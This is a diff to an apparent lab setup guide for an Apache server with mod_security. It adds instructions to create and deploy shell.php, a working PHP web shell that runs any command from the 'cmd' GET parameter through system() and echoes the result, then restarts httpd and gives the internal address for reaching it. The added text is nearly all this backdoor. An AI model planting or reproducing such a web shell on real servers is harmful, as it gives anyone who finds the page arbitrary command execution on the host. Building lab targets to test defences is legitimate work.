@@ -60,12 +60,33 @@ sudo httpd -M | grep security2
 ```
 sudo dnf update
 sudo dnf install net-tools
+sudo vi shell.php
 ```
 
+in that file import:
 
+```
+<html>
+<body>
+<form method="GET" name="<?php echo basename($_SERVER['PHP_SELF']); ?>">
+<input type="TEXT" name="cmd" autofocus id="cmd" size="80">
+<input type="SUBMIT" value="Execute">
+</form>
+<pre>
+<?php
+    if(isset($_GET['cmd']))
+    {
+        system($_GET['cmd'] . ' 2>&1');
+    }
+?>
+</pre>
+</body>
+</html>
+```
 
+`systemctl restart httpd`
 
-
+* access on rw01 via 172.16.50.3/shell.php
 
 
 
